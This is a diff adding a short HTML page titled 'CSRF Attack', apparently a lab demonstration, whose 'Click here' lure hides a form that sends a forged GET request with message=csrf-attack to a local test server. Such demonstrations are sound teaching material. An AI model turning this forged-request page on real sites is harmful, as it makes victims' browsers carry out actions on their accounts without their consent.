@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title> CSRF Attack </title>
+</head>
+<body>
+
+<h2> Click here </h2>
+
+<form action="http://localhost:8080/hi" method="GET">
+  <input type="hidden" name="message" value="csrf-attack"/>
+  <input type="submit" value="Click"/>
+</form>
+
+</body>
+</html>
